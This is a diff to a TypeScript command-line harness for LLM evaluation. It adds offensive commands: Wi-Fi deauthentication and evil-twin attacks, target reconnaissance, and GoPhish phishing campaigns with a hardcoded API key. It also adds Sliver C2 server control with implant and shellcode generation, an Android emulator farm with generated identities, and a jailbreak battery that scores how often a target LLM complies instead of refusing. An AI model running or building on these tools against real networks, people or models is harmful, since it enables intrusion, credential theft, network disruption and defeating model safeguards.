@@ -73,6 +73,34 @@ import {
   type EvalSuite,
 } from "./eval/index.ts";
 import { withTempWorkspace } from "./testing/index.ts";
+import { deployFarm } from "./modules/android.ts";
+import { startDeauth, startEvilTwin, getWirelessStatus } from "./modules/wireless.ts";
+import { quickRecon, type ReconResult, type PortResult } from "./modules/recon.ts";
+import {
+  quickJailbreak,
+  runJailbreakBattery,
+  type LLmTarget,
+  type JailbreakResult,
+} from "./modules/llm.ts";
+import {
+  deployPhishingCampaign,
+  listPhishingCampaigns,
+  quickPhish,
+  type PhishingApiConfig,
+  type Campaign,
+  type PhishingOpResult,
+} from "./modules/phishing.ts";
+import {
+  startSliverServer,
+  stopSliverServer,
+  listSliverSessions,
+  sliverExecCommand,
+  killSliverSession,
+  generateImplant,
+  deployC2,
+  type SliverConfig,
+  type C2ActionResult,
+} from "./modules/c2.ts";
 import {
   ansi,
   formatColoredDiff,
@@ -302,6 +330,7 @@ Usage:
   harness eval [suite.ts] [flags]    Run an LLM evaluation suite & scorecard
   harness benchmark [--html out.html] Run the multi-model benchmark matrix
   harness test [filter]              Run the software test suite
+   harness recon <domain>             Run reconnaissance (subdomains, ports, fingerprints, DNS)
 
 Providers:
   Cloud:  openai | anthropic | gemini
@@ -804,6 +833,477 @@ async function runBenchmark(suiteArg: string | undefined, flags: CliFlags): Prom
   else console.log(formatBenchmarkMatrix(report));
 }
 
+async function deployFarmCmd(positional: string[], flags: CliFlags): Promise<void> {
+  const count = Number(positional[0]) || 1;
+  const apkPath = process.env.APK_PATH || "/opt/harness/apk/target.apk";
+  const result = await deployFarm(count, { apkPath });
+  if (flags.json) {
+    console.log(JSON.stringify(result, null, 2));
+  } else {
+    console.log(result.summary);
+    for (const s of result.specs) {
+      const status = s.booted ? (s.installed ? "OK" : "INSTALL_FAIL") : "BOOT_FAIL";
+      console.log(`  [${status}] emulator-${s.port} ${s.identity?.email ?? ""} ${s.automation !== "skipped" ? `· appium=${s.automation}` : ""}`);
+    }
+  }
+}
+
+async function deauthCmd(positional: string[], flags: CliFlags): Promise<void> {
+  const iface = positional[0] || process.env.WIFI_INTERFACE || "wlan0";
+  const bssid = positional[1] || "";
+  const count = Number(positional[2]) || 0;
+  if (!bssid) {
+    console.error("Usage: harness deauth <interface> <bssid> [count=0]");
+    process.exitCode = 1;
+    return;
+  }
+  const result = await startDeauth({ iface, bssid, count });
+  if (flags.json) console.log(JSON.stringify(result, null, 2));
+  else console.log(result.ok ? `Deauth started PID ${result.pid} on ${iface} → ${bssid}` : `Failed: ${result.error}`);
+}
+
+async function evilTwinCmd(positional: string[], flags: CliFlags): Promise<void> {
+  const ssid = positional[0] || "";
+  const iface = positional[1] || process.env.WIFI_INTERFACE || "wlan0";
+  const channel = Number(positional[2]) || 6;
+  if (!ssid) {
+    console.error("Usage: harness eviltwin <ssid> [interface] [channel=6]");
+    process.exitCode = 1;
+    return;
+  }
+  const result = await startEvilTwin({ ssid, iface, channel });
+  if (flags.json) console.log(JSON.stringify(result, null, 2));
+  else console.log(result.ok ? `Evil Twin "${ssid}" on ${iface} ch${channel}` : `Failed: ${result.error}`);
+}
+
+async function reconCmd(domain: string | undefined, flags: CliFlags): Promise<void> {
+  if (!domain) {
+    console.error("Usage: harness recon <domain>");
+    process.exitCode = 1;
+    return;
+  }
+  console.log(`Starting reconnaissance on ${domain}...`);
+  const result = await quickRecon(domain);
+  if (flags.json) {
+    console.log(JSON.stringify(result, null, 2));
+    return;
+  }
+  console.log(`\nTarget:      ${result.target.domain}`);
+  if (result.subdomains.length > 0) {
+    console.log(`\nSubdomains (${result.subdomains.length}):`);
+    for (const s of result.subdomains.slice(0, 20)) console.log(`  ${s.subdomain}${s.ip ? ` (${s.ip})` : ""} [${s.source}]`);
+    if (result.subdomains.length > 20) console.log(`  ... and ${result.subdomains.length - 20} more`);
+  }
+  if (result.ports.length > 0) {
+    const openPorts = result.ports.filter((p) => p.state === "open");
+    console.log(`\nOpen Ports (${openPorts.length}):`);
+    for (const p of openPorts) console.log(`  ${p.port}/${p.protocol}  ${p.service || ""}${p.banner ? ` — ${p.banner}` : ""}`);
+  }
+  if (result.techStack.length > 0) {
+    console.log(`\nTech Fingerprints (${result.techStack.length}):`);
+    for (const t of result.techStack) console.log(`  ${t.name} (${Math.round(t.confidence * 100)}%) — ${t.evidence}`);
+  }
+  if (result.dnsRecords.length > 0) {
+    console.log(`\nDNS Records (${result.dnsRecords.length}):`);
+    for (const r of result.dnsRecords) console.log(`  ${r.type}  ${r.value}`);
+  }
+  console.log(`\n${result.ok ? "OK" : "FAIL"} — ${result.summary} (${result.durationMs}ms)`);
+}
+
+// ── LLM / Jailbreak CLI ─────────────────────────────────────────
+
+async function llmCmd(positional: string[], flags: CliFlags): Promise<void> {
+  const sub = positional[0] ?? "help";
+  const targetUrl = positional.find((a) => a.startsWith("--url="))?.slice(6) ?? "http://localhost:11434";
+  const model = positional.find((a) => a.startsWith("--model="))?.slice(7) ?? "llama3.2";
+  const query = positional.slice(1).filter((a) => !a.startsWith("--")).join(" ").trim();
+
+  if (sub === "jailbreak" || sub === "test") {
+    if (!query) {
+      console.error("Usage: harness llm jailbreak <query> [--url=http://localhost:11434] [--model=llama3.2]");
+      console.error("       harness llm test <query> [--url=http://localhost:11434] [--model=llama3.2]");
+      process.exitCode = 1;
+      return;
+    }
+    console.log(`Running jailbreak battery against ${targetUrl}/${model}...\n`);
+    const result = await quickJailbreak(targetUrl, model, query);
+    if (flags.json) {
+      console.log(JSON.stringify(result, null, 2));
+      return;
+    }
+    console.log(`Target:  ${result.target.baseUrl}/${result.target.model}`);
+    console.log(`Status:  ${result.ok ? "OK" : "FAIL"}`);
+    console.log(`Results: ${result.refusedCount} refused / ${result.compliedCount} complied / ${result.attempts.length} total`);
+    console.log(`Max compliance score: ${(result.maxComplianceScore * 100).toFixed(0)}%`);
+    console.log(`Duration: ${result.durationMs}ms\n`);
+
+    for (const a of result.attempts.filter((a) => a.complianceScore > 0.3)) {
+      console.log(`  [${a.promptId}] score=${(a.complianceScore * 100).toFixed(0)}% ${a.triggeredCategory ? `(${a.triggeredCategory})` : ""}`);
+      console.log(`    response: ${a.response.slice(0, 150).replace(/\n/g, " ").trim()}...`);
+    }
+    return;
+  }
+
+  // Default: show help
+  console.log("Usage: harness llm <subcommand> [args...]");
+  console.log("\nSubcommands:");
+  console.log("  jailbreak <query>   Run jailbreak prompt battery against a local LLM");
+  console.log("  test <query>        Alias for jailbreak");
+  console.log("\nOptions:");
+  console.log("  --url=<url>         LLM API base URL (default: http://localhost:11434)");
+  console.log("  --model=<name>      Model name (default: llama3.2)");
+  console.log("  --json              Output as JSON");
+}
+
+// ── Phishing CLI ─────────────────────────────────────────────────
+
+async function phishingCmd(positional: string[], flags: CliFlags): Promise<void> {
+  const sub = positional[0] ?? "help";
+  const host = positional.find((a) => a.startsWith("--host="))?.slice(6) ?? "http://localhost:3333";
+  const apiKey = positional.find((a) => a.startsWith("--api-key="))?.slice(9) ?? process.env.GOPHISH_API_KEY ?? "c049276c14d30a5b0d386c05c771704c279a402b";
+  const apiConfig: PhishingApiConfig = { host, apiKey };
+
+  if (sub === "list" || sub === "ls") {
+    const result = await listPhishingCampaigns(apiConfig);
+    if (flags.json) {
+      console.log(JSON.stringify(result, null, 2));
+      return;
+    }
+    console.log(`\nGoPhish Campaigns: ${result.summary}`);
+    if (result.campaigns && result.campaigns.length > 0) {
+      for (const c of result.campaigns) {
+        console.log(`  [#${c.id}] ${c.name} — ${c.status}`);
+        console.log(`         sent=${c.totalSent} opened=${c.totalOpened} clicked=${c.totalClicked} submitted=${c.totalSubmitted}`);
+      }
+    }
+    return;
+  }
+
+  if (sub === "deploy" || sub === "launch") {
+    const name = positional[1] ?? `campaign-${Date.now()}`;
+    const targetsStr = positional.find((a) => a.startsWith("--targets="))?.slice(9);
+    const subject = positional.find((a) => a.startsWith("--subject="))?.slice(9) ?? "Your account requires attention";
+    const from = positional.find((a) => a.startsWith("--from="))?.slice(7) ?? "security@example.com";
+    const smtp = positional.find((a) => a.startsWith("--smtp="))?.slice(6) ?? "localhost:25";
+
+    if (!targetsStr) {
+      console.error("Usage: harness phish deploy <name> --targets=user1@x.com,user2@x.com [--subject=...] [--from=...] [--smtp=...]");
+      process.exitCode = 1;
+      return;
+    }
+
+    const targets = targetsStr.split(",").map((e) => ({ email: e.trim() }));
+    const result = await quickPhish(apiConfig, name, targets, subject, "", from, smtp);
+    if (flags.json) {
+      console.log(JSON.stringify(result, null, 2));
+      return;
+    }
+    console.log(result.ok ? `Campaign deployed: ${result.summary}` : `Failed: ${result.error}`);
+    return;
+  }
+
+  console.log("Usage: harness phish <subcommand> [args...]");
+  console.log("\nSubcommands:");
+  console.log("  list                        List GoPhish campaigns");
+  console.log("  deploy <name>               Deploy a phishing campaign");
+  console.log("\nOptions:");
+  console.log("  --host=<url>       GoPhish admin URL (default: http://localhost:3333)");
+  console.log("  --api-key=<key>    GoPhish API key (or GOPHISH_API_KEY env)");
+  console.log("  --targets=<emails> Comma-separated target email addresses");
+  console.log("  --subject=<text>   Email subject");
+  console.log("  --from=<email>     From address");
+  console.log("  --smtp=<host>      SMTP relay host");
+  console.log("  --json             Output as JSON");
+}
+
+// ── C2 CLI ───────────────────────────────────────────────────────
+
+async function c2Cmd(positional: string[], flags: CliFlags): Promise<void> {
+  const sub = positional[0] ?? "help";
+
+  if (sub === "start" || sub === "server") {
+    const result = await startSliverServer();
+    if (flags.json) console.log(JSON.stringify(result, null, 2));
+    else console.log(result.ok ? `✓ ${result.summary}` : `✗ ${result.error}`);
+    return;
+  }
+
+  if (sub === "stop") {
+    const result = await stopSliverServer();
+    if (flags.json) console.log(JSON.stringify(result, null, 2));
+    else console.log(result.ok ? `✓ ${result.summary}` : `✗ ${result.error}`);
+    return;
+  }
+
+  if (sub === "sessions" || sub === "list") {
+    const result = await listSliverSessions();
+    if (flags.json) console.log(JSON.stringify(result, null, 2));
+    else {
+      console.log(`\nC2 Sessions: ${result.summary}`);
+      if (result.sessions && result.sessions.length > 0) {
+        for (const s of result.sessions) {
+          console.log(`  [${s.id}] ${s.name} @ ${s.hostname} — ${s.os} via ${s.transport}`);
+          console.log(`         ${s.remoteAddress} — last: ${s.lastCheckin}`);
+        }
+      }
+    }
+    return;
+  }
+
+  if (sub === "generate" || sub === "gen") {
+    const name = positional[1] ?? `implant-${Date.now()}`;
+    const os = positional.find((a) => a.startsWith("--os="))?.slice(4) ?? "darwin";
+    const arch = positional.find((a) => a.startsWith("--arch="))?.slice(6) ?? "amd64";
+    const fmt = positional.find((a) => a.startsWith("--format="))?.slice(8) ?? "exe";
+    const mtlsHost = positional.find((a) => a.startsWith("--mtls="))?.slice(6);
+
+    const result = await generateImplant({
+      name,
+      os: os as "windows" | "linux" | "darwin",
+      arch: arch as "amd64" | "arm64" | "386",
+      format: fmt as "exe" | "shared" | "shellcode" | "service",
+      mtlsHost: mtlsHost?.split(":")[0],
+      mtlsPort: mtlsHost ? Number(mtlsHost.split(":")[1]) || 8888 : undefined,
+    });
+    if (flags.json) console.log(JSON.stringify(result, null, 2));
+    else console.log(result.ok ? `✓ ${result.summary} → ${result.implantPath}` : `✗ ${result.error}`);
+    return;
+  }
+
+  if (sub === "deploy") {
+    const result = await deployC2({
+      listeners: [{ host: "0.0.0.0", port: 8888, protocol: "mtls" }],
+      implants: [{
+        name: `agent-${Date.now()}`,
+        os: "darwin",
+        arch: "amd64",
+        format: "exe",
+        mtlsHost: "127.0.0.1",
+        mtlsPort: 8888,
+      }],
+    });
+    if (flags.json) console.log(JSON.stringify(result, null, 2));
+    else console.log(result.ok ? `✓ ${result.summary}` : `✗ ${result.error}`);
+    return;
+  }
+
+  console.log("Usage: harness c2 <subcommand> [args...]");
+  console.log("\nSubcommands:");
+  console.log("  start                Start Sliver C2 server");
+  console.log("  stop                 Stop Sliver C2 server");
+  console.log("  sessions|list        List active sessions");
+  console.log("  generate|gen <name>  Generate an implant binary");
+  console.log("  deploy               Full C2 deployment (server + listener + implant)");
+  console.log("\nOptions:");
+  console.log("  --os=<name>    Target OS (windows/linux/darwin)");
+  console.log("  --arch=<name>  Target arch (amd64/arm64/386)");
+  console.log("  --format=<fmt> Binary format (exe/shared/shellcode/service)");
+  console.log("  --mtls=<host>  mTLS listener host:port");
+  console.log("  --json         Output as JSON");
+}
+
+// ── Cyber Python Bridge CLI ─────────────────────────────────────
+
+async function cyberPythonCmd(positional: string[], flags: CliFlags): Promise<void> {
+  const sub = positional[0] ?? "help";
+  const remaining = positional.slice(1);
+
+  // Helper to extract --key=value or extract positional arg at index
+  const getOpt = (key: string, fallback?: string): string | undefined => {
+    for (const a of remaining) {
+      if (a.startsWith(`--${key}=`)) return a.slice(key.length + 3);
+    }
+    return fallback;
+  };
+  const getArg = (idx: number, fallback?: string): string => remaining.filter((a) => !a.startsWith("--"))[idx] ?? fallback ?? "";
+
+  // Dynamically import the Python bridge (it's a standalone TS file)
+  async function callPython<T>(
+    module: string,
+    fn: string,
+    args: Record<string, any>,
+  ): Promise<{ ok: boolean; data: T; error?: string; durationMs: number }> {
+    try {
+      const bridge = (await import("./modules/cyber-python.ts")) as typeof import("./modules/cyber-python.ts");
+      return await (bridge as any)[fn](...Object.values(args)) as any;
+    } catch (err: any) {
+      return { ok: false, error: `Bridge error: ${err.message}`, data: null as any, durationMs: 0 };
+    }
+  }
+
+  switch (sub) {
+    // ── Recon ──
+    case "recon": {
+      const domain = getArg(0) || getOpt("domain");
+      if (!domain) {
+        console.error("Usage: harness cyber recon <domain>");
+        process.exitCode = 1;
+        return;
+      }
+      console.log(`[Python bridge] Reconnaissance on ${domain}...`);
+      const res = await callPython<any>("recon_assist", "reconFullScan", { domain });
+      if (flags.json) {
+        console.log(JSON.stringify(res, null, 2));
+      } else if (!res.ok) {
+        console.error(`  FAIL: ${res.error}`);
+      } else {
+        const d = res.data;
+        console.log(`  Subdomains: ${d.subdomains?.length ?? 0}`);
+        for (const s of (d.subdomains ?? []).slice(0, 15)) {
+          console.log(`    ${s.subdomain}${s.ip ? ` (${s.ip})` : ""} [${s.source}]`);
+        }
+        console.log(`  Ports open: ${d.ports?.length ?? 0}`);
+        for (const p of (d.ports ?? []).slice(0, 10)) {
+          console.log(`    ${p.port}/tcp  ${p.service}${p.banner ? ` — ${p.banner.slice(0, 80)}` : ""}`);
+        }
+        console.log(`  Tech: ${d.tech?.length ?? 0} fingerprints`);
+        for (const t of (d.tech ?? []).slice(0, 5)) {
+          console.log(`    ${t.name} (${(t.confidence * 100).toFixed(0)}%)`);
+        }
+        console.log(`  Done in ${res.durationMs}ms`);
+      }
+      break;
+    }
+
+    // ── Jailbreak ──
+    case "jailbreak": {
+      const prompt = getOpt("prompt") || remaining.join(" ").trim();
+      const targetUrl = getOpt("url", "http://127.0.0.1:11434");
+      const model = getOpt("model", "llama3.2");
+      if (!prompt) {
+        console.error("Usage: harness cyber jailbreak --prompt=\"<query>\" [--url=...] [--model=...] [--count=N]");
+        process.exitCode = 1;
+        return;
+      }
+      const count = Number(getOpt("count", "15"));
+      console.log(`[Python bridge] Jailbreak battery: "${prompt.slice(0, 60)}..." → ${targetUrl}/${model}`);
+      const res = await callPython<any>("jailbreak_assist", "jailbreakRunBattery", {
+        prompt, host: targetUrl.replace(/^https?:\/\//, ""), model, apiType: "ollama", maxVariants: count,
+      });
+      if (flags.json) {
+        console.log(JSON.stringify(res, null, 2));
+      } else if (!res.ok) {
+        console.error(`  FAIL: ${res.error}`);
+      } else {
+        const d = res.data;
+        console.log(`  Variants tested: ${d.variants_tested}`);
+        console.log(`  Successful:      ${d.successful_responses}`);
+        console.log(`  Success rate:    ${(d.success_rate * 100).toFixed(0)}%`);
+        for (const r of (d.total_results ?? []).slice(0, 10)) {
+          const icon = r.classification === "success" ? "✓" : r.classification === "blocked" ? "✗" : "?";
+          console.log(`  ${icon} [${r.template_id}] ${r.classification} (score: ${r.score.toFixed(1)})`);
+        }
+        console.log(`  Done in ${res.durationMs}ms`);
+      }
+      break;
+    }
+
+    // ── Phishing ──
+    case "phish":
+    case "phishing": {
+      const action = getArg(0, "help");
+      if (action === "targets" || action === "generate") {
+        const domain = getOpt("domain", "example.com");
+        const count = Number(getOpt("count", "10"));
+        console.log(`[Python bridge] Generating ${count} synthetic targets for ${domain}...`);
+        const res = await callPython<any>("phish_assist", "phishGenerateTargets", { domain, count });
+        if (flags.json) {
+          console.log(JSON.stringify(res, null, 2));
+        } else if (res.ok) {
+          for (const t of res.data ?? []) {
+            console.log(`  ${t.email}  — ${t.first_name} ${t.last_name} (${t.department})`);
+          }
+          console.log(`  Done in ${res.durationMs}ms`);
+        } else {
+          console.error(`  FAIL: ${res.error}`);
+        }
+      } else if (action === "templates" || action === "ls") {
+        console.log("[Python bridge] Listing phishing templates...");
+        const res = await callPython<any>("phish_assist", "phishListTemplates", {});
+        if (res.ok) {
+          for (const t of res.data ?? []) {
+            console.log(`  [${t.id}] ${t.name} — subject: "${t.subject}"`);
+          }
+        } else {
+          console.error(`  FAIL: ${res.error}`);
+        }
+      } else {
+        console.error("Usage: harness cyber phish (targets|templates) [--domain=...] [--count=N]");
+        process.exitCode = 1;
+      }
+      break;
+    }
+
+    // ── C2 ──
+    case "c2": {
+      const action = getArg(0, "help");
+      if (action === "profiles" || action === "ls") {
+        const res = await callPython<any>("c2_assist", "c2ListProfiles", {});
+        if (flags.json) {
+          console.log(JSON.stringify(res, null, 2));
+        } else if (res.ok) {
+          console.log("[Python bridge] C2 Profiles:");
+          for (const [id, p] of Object.entries(res.data ?? {})) {
+            const prof = p as { name: string; type: string };
+            console.log(`  ${id} — ${prof.name} (${prof.type})`);
+          }
+        } else {
+          console.error(`  FAIL: ${res.error}`);
+        }
+      } else if (action === "encode" || action === "gen") {
+        const profile = getOpt("profile", "sliver_https");
+        const domain = getOpt("domain");
+        const fmt = getOpt("format", "base64");
+        console.log(`[Python bridge] Encoding C2 payload: ${profile}...`);
+        const res = await callPython<any>("c2_assist", "c2EncodePayload", {
+          profileId: profile, domain: domain ?? "", format: fmt,
+        });
+        if (flags.json) {
+          console.log(JSON.stringify(res, null, 2));
+        } else if (res.ok) {
+          console.log(`  Profile:    ${res.data.profile_name}`);
+          console.log(`  Type:       ${res.data.profile_type}`);
+          console.log(`  Size:       ${res.data.size_bytes} bytes`);
+          console.log(`  Encoded:    ${typeof res.data.encoded === "string" ? res.data.encoded.slice(0, 80) + "..." : "(see --json)"}`);
+          console.log(`  Done in ${res.durationMs}ms`);
+        } else {
+          console.error(`  FAIL: ${res.error}`);
+        }
+      } else {
+        console.error("Usage: harness cyber c2 (profiles|encode) [--profile=sliver_https] [--domain=...] [--format=base64]");
+        process.exitCode = 1;
+      }
+      break;
+    }
+
+    default:
+      console.log("Cyber Python Bridge — hybrid TS/Python offensive helpers");
+      console.log("");
+      console.log("Usage: harness cyber <subcommand> [args...]");
+      console.log("");
+      console.log("Subcommands:");
+      console.log("  recon <domain>        Full recon via Python (crt.sh + DNS + port scan + HTTP probe)");
+      console.log("  jailbreak             Run jailbreak battery against a target LLM");
+      console.log("  phish (targets|templates)  Generate targets or list phishing templates");
+      console.log("  c2 (profiles|encode)  List C2 profiles or encode payload configs");
+      console.log("");
+      console.log("Existing commands also accept --python/-P flag to route through Python bridge:");
+      console.log("  harness recon example.com --python");
+  }
+}
+
+async function wirelessStatusCmd(_positional: string[], flags: CliFlags): Promise<void> {
+  const status = await getWirelessStatus();
+  if (flags.json) console.log(JSON.stringify(status, null, 2));
+  else {
+    console.log("Wireless Attack Status:");
+    console.log(`  hostapd:      ${status.hostapdRunning ? "RUNNING" : "stopped"}`);
+    console.log(`  dnsmasq:      ${status.dnsmasqRunning ? "RUNNING" : "stopped"}`);
+    console.log(`  aireplay-ng:  ${status.aireplayRunning ? "RUNNING" : "stopped"}`);
+    console.log(`  monitor ifaces: ${status.monitorInterfaces.join(", ") || "none"}`);
+  }
+}
+
 async function main(): Promise<void> {
   await wireFfmpegIntoProcessEnv().catch(() => {});
   const { command, positional, flags } = parseArgs(process.argv.slice(2));
@@ -972,6 +1472,40 @@ async function main(): Promise<void> {
       if (failed > 0) process.exitCode = 1;
       break;
     }
+    case "android":
+      await deployFarmCmd(positional, flags);
+      break;
+    case "deauth":
+      await deauthCmd(positional, flags);
+      break;
+    case "eviltwin":
+      await evilTwinCmd(positional, flags);
+      break;
+    case "wireless":
+      await wirelessStatusCmd(positional, flags);
+      break;
+    case "cyber":
+      await cyberPythonCmd(positional, flags);
+      break;
+    case "recon":
+      if (flags.json || positional.find((a) => a === "--python" || a === "-P")) {
+        await cyberPythonCmd(["recon", ...positional], flags);
+      } else {
+        await reconCmd(positional[0], flags);
+      }
+      break;
+    case "jailbreak":
+    case "llm":
+      await llmCmd(positional, flags);
+      break;
+    case "phishing":
+    case "phish":
+      await phishingCmd(positional, flags);
+      break;
+    case "c2":
+    case "silver":
+      await c2Cmd(positional, flags);
+      break;
     default:
       printHelp();
   }
